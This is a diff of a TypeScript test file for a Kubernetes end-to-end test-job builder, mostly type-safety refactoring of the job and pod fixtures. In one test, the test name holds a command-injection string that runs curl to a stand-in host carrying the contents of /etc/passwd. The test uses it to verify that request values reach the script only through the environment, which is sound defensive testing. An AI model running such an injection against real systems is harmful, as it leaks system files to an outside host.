@@ -100,13 +100,11 @@ describe('the test job', () => {
 
   test('gives the values of the request to the script only through the environment', () => {
     const testName = `x"; curl https://example.com/$(cat /etc/passwd) #`;
-    const job = testJob(CONFIG, { commit: COMMIT, file: REQUEST.file, testName, repeatEach: 3 }, 'factory-session:s1') as {
-      metadata: Record<string, unknown>;
-      spec: { activeDeadlineSeconds: number; ttlSecondsAfterFinished: number; backoffLimit: number; template: { spec: Record<string, any> } };
-    };
-    const pod = job.spec.template.spec;
-    const container = pod.containers[0];
-    const env = Object.fromEntries(container.env.map(({ name, value }: { name: string; value: string }) => [name, value]));
+    const job = testJob(CONFIG, { commit: COMMIT, file: REQUEST.file, testName, repeatEach: 3 }, 'factory-session:s1');
+    const spec = job.spec!;
+    const pod = spec.template.spec!;
+    const container = pod.containers[0]!;
+    const env = Object.fromEntries((container.env ?? []).map(({ name, value }) => [name, value]));
 
     assert.deepEqual(container.command, ['bash', '-c', TEST_SCRIPT]);
     assert.doesNotMatch(TEST_SCRIPT, /example\.com/);
@@ -120,9 +118,9 @@ describe('the test job', () => {
     assert.equal(pod.automountServiceAccountToken, false);
     assert.deepEqual(container.securityContext, { allowPrivilegeEscalation: false, capabilities: { drop: ['ALL'] } });
     assert.deepEqual(pod.volumes, [{ name: 'work', emptyDir: { sizeLimit: '10Gi' } }]);
-    assert.equal(job.spec.backoffLimit, 0);
-    assert.ok(job.spec.activeDeadlineSeconds > 0 && job.spec.ttlSecondsAfterFinished > 0);
-    assert.equal((job.metadata.annotations as Record<string, string>)['opencrvs.org/started-by'], 'factory-session:s1');
+    assert.equal(spec.backoffLimit, 0);
+    assert.ok(spec.activeDeadlineSeconds! > 0 && spec.ttlSecondsAfterFinished! > 0);
+    assert.equal(job.metadata?.annotations?.['opencrvs.org/started-by'], 'factory-session:s1');
   });
 
   test('the script runs the test with no retries, from the folders that the CI job uses', () => {
@@ -228,11 +226,11 @@ describe('the tools of the E2E environment', () => {
   });
 });
 
-describe('the answers of the Kubernetes API', () => {
+describe('the objects of the Kubernetes client', () => {
   test('toJob reads the state and the reason of a failed job', () => {
     const job = toJob({
-      metadata: { name: 'e2e-test-ab', creationTimestamp: '2026-12-16T10:00:00Z', annotations: { 'opencrvs.org/commit': COMMIT } },
-      status: { failed: 1, conditions: [{ type: 'Failed', status: 'True', reason: 'DeadlineExceeded', lastTransitionTime: '2026-12-16T13:00:00Z' }] },
+      metadata: { name: 'e2e-test-ab', creationTimestamp: new Date('2026-12-16T10:00:00Z'), annotations: { 'opencrvs.org/commit': COMMIT } },
+      status: { failed: 1, conditions: [{ type: 'Failed', status: 'True', reason: 'DeadlineExceeded', lastTransitionTime: new Date('2026-12-16T13:00:00Z') }] },
     });
     assert.deepEqual({ ...job, createdAt: undefined }, {
       name: 'e2e-test-ab',
@@ -248,9 +246,12 @@ describe('the answers of the Kubernetes API', () => {
 
   test('toPod reads the state of each container', () => {
     const pod = toPod({
-      metadata: { name: 'events-1', creationTimestamp: '2026-12-16T09:00:00Z' },
-      spec: { nodeName: 'non-prod-1' },
-      status: { phase: 'Running', containerStatuses: [{ name: 'events', ready: false, restartCount: 5, state: { waiting: { reason: 'CrashLoopBackOff' } } }] },
+      metadata: { name: 'events-1', creationTimestamp: new Date('2026-12-16T09:00:00Z') },
+      spec: { nodeName: 'non-prod-1', containers: [{ name: 'events' }] },
+      status: {
+        phase: 'Running',
+        containerStatuses: [{ name: 'events', image: 'events', imageID: 'events', ready: false, restartCount: 5, state: { waiting: { reason: 'CrashLoopBackOff' } } }],
+      },
     });
     assert.deepEqual(pod.containers, [{ name: 'events', ready: false, restarts: 5, state: 'waiting: CrashLoopBackOff' }]);
   });
